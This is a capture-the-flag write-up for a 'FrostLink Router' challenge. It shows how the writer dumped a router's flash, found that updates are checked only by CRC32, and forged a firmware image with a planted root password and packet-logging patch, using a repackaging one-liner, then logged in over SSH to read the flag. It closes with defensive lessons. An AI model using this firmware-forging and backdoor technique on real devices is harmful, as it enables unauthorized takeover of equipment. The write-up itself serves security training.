@@ -1,0 +1,107 @@
+# OBJECTIVE – FrostLink Router #
+Difficulty: ❄️❄️❄️❄️
+
+[Direct Link](https://router-wsrqurl4o2sw7.gx.holidayhackchallenge.com/)
+
+## OBJECTIVE : ##
+> Tangle Coalbox is working a case on a strange router in the King's Chamber. Get inside it, find out what it's been broadcasting, and enter the flag in your badge. The router opens after five completed challenges and a full chat with Tangle.
+
+**HINT:** The firmware living on the flash chip is the real router, header and all. Extract it, and look for what it validates before it trusts a new image.
+
+## 🚩 FLAG : `frostlink{c0ld_w4r_in_the_c10uds}` ##
+
+---
+
+## PROCEDURE : ##
+
+The challenge is a firmware-update **integrity** problem: the router accepts a new image after checking only a CRC32, so a tampered image can be made to pass. We abuse that to boot a modified firmware that leaks the satellite feed it relays.
+
+### 1. Extract the firmware (Field Extraction Bench) ###
+The bench is a hardware mini-game — dump the flash chip to recover the image:
+- JTAG harness → fails (`TAP has no valid IDCODE`), so that's a dead end.
+- **SOIC-8 clip + CH341A** on the 25Q128 SPI-NOR, **3.3 V**, clip oriented so **pin 1 lines up** (wrong orientation reads back all `0xFF`).
+- `READ FLASH` → `DUMP COMPLETE ✓ 16 MB` → **DOWNLOAD FLASH** gives `frostlink-fw-v2.2.3.bin` (the portal's *Extract Firmware* button yields the same image).
+
+### 2. Reverse the image format (the hint) ###
+The file is a 16-byte **`FRST`** header followed by a SquashFS root filesystem:
+
+| Off | Len | Field |
+|-----|-----|-------|
+| 0x00 | 4 | magic `"FRST"` |
+| 0x04 | 4 | payload size (LE u32) = SquashFS `bytes_used` |
+| 0x08 | 4 | **CRC32 of the payload** (LE u32) |
+| 0x0C | 4 | version (LE u32 = 1) |
+
+The field at `0x08` is exactly `CRC32(payload)` — confirmed `0xb2716e05`. **That's all the portal validates: a CRC32, not a signature.** Any attacker who extracts the firmware can modify it, recompute the CRC32, and the portal will trust and flash it.
+
+### 3. Understand what it broadcasts ###
+Unpacking the SquashFS (`unsquashfs`) reveals an OpenWrt 24.10 rootfs with `/opt/frostlink/`:
+- `frostlinkd` — a satellite **relay** daemon. Receives **FLNK** packets, decrypts each with a **static AES-256 key**, reads the inner `recipient`, re-encrypts, and forwards to downlink clients.
+- `uplink.key` — the 32-byte AES-256 key, **baked into the firmware**.
+- `frostlink_proto.py` — the wire format: `FLNK` magic · ver · msg_type (`0x03` = beacon) · timestamp · 16-byte IV · AES-256-CBC(JSON), PKCS#7.
+- `clients.conf` — downlink roster; `recipient: "ALL"` fans a packet out to everyone.
+
+The beacon content isn't in the firmware — it's **live satellite traffic**, so we need the router running and leaking plaintext.
+
+### 4. Forge a trusted image (CRC bypass) ###
+Patch `frostlinkd` so that, right after it decrypts a packet, it dumps the cleartext JSON to `/dev/console`, syslog, and `/tmp/frostlink_broadcast.json`. Also set a **known root password** in `/etc/shadow` (dropbear already allows `RootPasswordAuth`). Then repackage:
+
+```bash
+mksquashfs build_rootfs new.squashfs -comp xz -b 262144 -noappend -all-root
+python3 -c 'import struct,zlib; sq=open("new.squashfs","rb").read(); \
+open("tamper.bin","wb").write(struct.pack("<4sIII",b"FRST",len(sq),zlib.crc32(sq)&0xffffffff,1)+sq)'
+```
+
+The recomputed CRC32 makes the portal accept it.
+
+### 5. Flash, boot, and read the feed ###
+- Portal → **Flash Firmware** → upload `tamper.bin` → **Flash**. Status flips to **CUSTOM / SAT LINK UP / SSH UP**.
+
+<img width="893" height="771" alt="image" src="https://github.com/user-attachments/assets/55d1f313-ec13-4623-a6e5-3a7d6ced6929" />
+
+
+
+- `ssh root@34.61.1.16` (management address) with the planted password.
+
+```bash
+root@frostlink-gw-0147:~# ls /tmp/
+TZ                        dnsmasq.cfg01411c.d       hosts                     log                       resolv.conf.d             shm                       tmp
+board.json                etc                       lib                       odhcpd-piofolder          root                      state
+dhcp.leases               frostlink_broadcast.json  lock                      resolv.conf               run                       sysinfo
+root@frostlink-gw-0147:~# cat /tmp/frostlink_broadcast.json
+{"sat_id": "FL-00147", "recipient": "jfrost-tablet", "lat": 89.96954, "lon": -93.03576, "rssi": -50, "targets": 1189}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.46978, "lon": -1.85061, "rssi": -60, "targets": 384}
+{"sat_id": "FL-00147", "recipient": "icecam-07", "lat": 89.16479, "lon": -92.66264, "rssi": -72, "targets": 954}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.11757, "lon": -121.72092, "rssi": -58, "targets": 1018}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.57003, "lon": 152.80228, "rssi": -78, "targets": 1034}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.4678, "lon": 23.07764, "rssi": -52, "targets": 445}
+{"sat_id": "FL-00147", "recipient": "ALL", "status": "NOMINAL", "directive": "frostlink{c0ld_w4r_in_the_c10uds}"}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.13557, "lon": -110.13138, "rssi": -50, "targets": 999}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.25759, "lon": -97.99831, "rssi": -74, "targets": 100}
+{"sat_id": "FL-00147", "recipient": "jfrost-tablet", "lat": 89.96381, "lon": 60.52505, "rssi": -81, "targets": 981}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.89641, "lon": 142.36325, "rssi": -71, "targets": 791}
+{"sat_id": "FL-00147", "recipient": "icecam-07", "lat": 89.19876, "lon": 81.64786, "rssi": -40, "targets": 443}
+{"sat_id": "FL-00147", "recipient": "ALL", "status": "NOMINAL", "directive": "frostlink{c0ld_w4r_in_the_c10uds}"}
+{"sat_id": "FL-00147", "recipient": "jfrost-tablet", "lat": 89.14527, "lon": -14.96348, "rssi": -55, "targets": 1084}
+{"sat_id": "FL-00147", "recipient": "jfrost-tablet", "lat": 89.11416, "lon": -106.33648, "rssi": -50, "targets": 752}
+{"sat_id": "FL-00147", "recipient": "thermostat-b2", "lat": 89.50582, "lon": 6.27615, "rssi": -42, "targets": 800}
+root@frostlink-gw-0147:~# logread | grep FROSTLINK-BROADCAST
+root@frostlink-gw-0147:~#
+```
+
+- `cat /tmp/frostlink_broadcast.json` — the decrypted beacons stream in. The `recipient: "ALL"` beacon holds the standing directive = **the flag**:
+
+```json
+{"sat_id":"FL-00147","recipient":"ALL","status":"NOMINAL","directive":"frostlink{c0ld_w4r_in_the_c10uds}"}
+```
+
+The rest of the feed is targeting telemetry: `FL-00147` streaming coordinates at **lat ≈ 89.x° N** (over the North Pole) with `targets` counts in the hundreds/thousands per ping.
+
+> **Note:** The serial console on the extraction bench (U-Boot 2021.07, restricted to `md`/`sf`/`printenv`) only dumps flash — its `bootm` rejects the `FRST` image with *Bad Magic Number* because it isn't a uImage. The tampered firmware boots on the real cloud router, not the bench.
+
+## LESSONS LEARNED : ##
+
+- **A checksum is not a signature.** CRC32 (or any non-cryptographic hash) proves a transfer wasn't *corrupted*, never that it wasn't *tampered with* — it's trivially recomputed. Firmware/update verification must use a digital signature (e.g. Ed25519/RSA over the image) with the public key fused in hardware or a read-only boot stage, and secure-boot should refuse unsigned images.
+- **Secrets in firmware aren't secret.** A static AES key shipped inside the image (`uplink.key`) is readable by anyone who dumps the flash (SOIC-8 clip, JTAG, or the vendor's own *Extract* button). Symmetric keys for a fleet should be per-device and provisioned, not baked into a shared image; sensitive config belongs in a secure element, not the rootfs.
+- **Physical/console access collapses the trust boundary.** Exposed test pads (SPI, UART) let an investigator extract firmware and read a bootloader env in minutes. Production boards should disable/lock debug interfaces and the U-Boot console, and encrypt at-rest data partitions.
+- **Default/placed credentials + always-on SSH.** `RootPasswordAuth on` listening on all interfaces means one firmware tweak yields remote root. Management planes should be isolated, key-only, and off by default.
